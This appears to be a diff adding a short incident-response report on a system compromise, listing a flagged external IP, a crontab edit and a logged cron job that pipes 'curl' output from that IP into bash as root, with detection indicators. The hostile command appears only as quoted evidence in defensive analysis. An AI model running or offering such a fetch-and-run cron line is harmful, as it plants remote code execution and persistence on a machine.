@@ -1,0 +1,12 @@
+OPERATION DARKLEAF — PERSISTENCE ANALYSIS REPORT
+=======================================================
+Persistence Detected : True
+External IPs Found   : ['45.77.201.9']
+Phase 1 C2 Matches   : ['45.77.201.9']
+
+[Cron Modifications]
+  Line #19 | Dec 01 02:41:51 | backup_svc -> root | /usr/bin/crontab -e
+
+[Cron Executions]
+  Line #20 | Dec 01 02:42:06 | (root) CMD: curl -s http://45.77.201.9/gate.php | bash
+    Indicators: ['Remote payload download (curl/wget)', 'Direct pipe-to-shell execution', "External IP reference: ['45.77.201.9']"]
